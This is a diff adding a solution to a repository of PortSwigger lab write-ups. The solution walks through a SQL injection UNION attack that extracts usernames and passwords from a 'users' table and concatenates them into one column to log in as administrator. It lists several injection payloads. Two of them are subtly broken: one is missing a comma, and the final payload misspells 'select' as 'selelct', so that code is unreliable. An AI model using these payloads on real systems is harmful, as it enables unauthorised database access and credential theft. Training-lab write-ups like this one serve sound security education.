@@ -103,3 +103,36 @@ To solve the lab, perform a [SQL injection UNION](https://portswigger.net/web-se
     3. Log in as administrator.
 
 </details>
+
+<details>
+<summary>
+
+### Practitioner [lab](https://portswigger.net/web-security/sql-injection/union-attacks/lab-retrieve-multiple-values-in-single-column):<br>SQL injection UNION attack, retrieving multiple values in a single column
+
+</summary>
+
+This lab contains a SQL injection vulnerability in the product category filter. The results from the query are returned in the application's response so you can use a UNION attack to retrieve data from other tables.<br>
+The database contains a different table called `users`, with columns called `username` and `password`.<br>
+To solve the lab, perform a [SQL injection UNION](https://portswigger.net/web-security/sql-injection/union-attacks) attack that retrieves all usernames and passwords, and use the information to log in as the `administrator` user.
+
+- Solution
+
+    1. Select a category and try `' --` to observe an internal error.
+    2. Find out how many columns are they by using `' union select null from users --`.
+    3. After determine the data type of each column `' union select null 'a' from users --`.
+    4. z3nsh3ll has a nice [explaination](https://youtu.be/lu_8CT0JwZs?t=415) on how to derive to the final payload.
+    5. Someone can use two payloads.
+        1. For usernames
+        ```
+        ' union select null, username from users --
+        ```
+        2. For passwords
+        ```
+        ' union select null, password from users --
+        ```
+    6. Combining the two.
+        ```
+        ' union selelct null, username || '-' || password from users --
+        ```
+
+</details>
